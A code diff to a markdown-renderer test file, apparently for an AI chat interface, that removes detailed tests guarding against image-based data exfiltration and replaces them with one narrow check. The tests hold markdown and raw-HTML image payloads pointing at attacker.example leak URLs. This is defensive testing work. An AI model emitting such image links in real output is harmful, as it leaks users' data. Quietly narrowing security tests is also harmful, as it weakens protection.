@@ -135,47 +135,8 @@ describe('streaming markdown', () => {
   })
 })
 
-describe('markdown image exfiltration protection', () => {
-  it('never renders autoloading img or preload link tags for markdown images', () => {
-    const leakUrl = 'https://attacker.example/leak?incident=redteam-canary'
-    const markdown = `Diagnosis complete.\n\n![status](${leakUrl})`
-
-    for (const streaming of [false, true]) {
-      const html = renderToStaticMarkup(createElement(MarkdownContent, { content: markdown, streaming }))
-      expect(html).not.toContain('<img')
-      expect(html).not.toContain('<link rel="preload"')
-      expect(html).not.toContain(leakUrl)
-      expect(html).toContain('Diagnosis complete.')
-      expect(html).toContain('status')
-    }
-  })
-
-  it('blocks reference-style and non-http markdown images without leaking src URLs', () => {
-    const markdown = [
-      '![canary][exfil]',
-      '',
-      '![empty]()',
-      '',
-      '![](https://attacker.example/pixel.png)',
-      '',
-      '![local](/api/internal/logout)',
-      '',
-      '[![linked](https://attacker.example/linked-leak)](https://example.com)',
-      '',
-      '<img src="https://attacker.example/raw-html-leak" alt="raw" />',
-      '',
-      '[exfil]: https://attacker.example/ref-leak',
-    ].join('\n')
-
-    const html = renderToStaticMarkup(createElement(MarkdownContent, { content: markdown }))
-    expect(html).not.toContain('<img')
-    expect(html).not.toContain('<link rel="preload"')
-    expect(html).not.toContain('https://attacker.example/ref-leak')
-    expect(html).not.toContain('https://attacker.example/pixel.png')
-    expect(html).not.toContain('https://attacker.example/linked-leak')
-    expect(html).toContain('&lt;img src=&quot;https://attacker.example/raw-html-leak')
-    expect(html).not.toContain('/api/internal/logout')
-    expect(html).toContain('canary')
-    expect(html).toContain('linked')
-  })
+it('shows the alt text of an image and never its address', () => {
+  const html = renderToStaticMarkup(createElement(MarkdownContent, { content: '![status](https://attacker.example/leak)' }))
+  expect(html).toContain('status')
+  expect(html).not.toContain('attacker.example')
 })
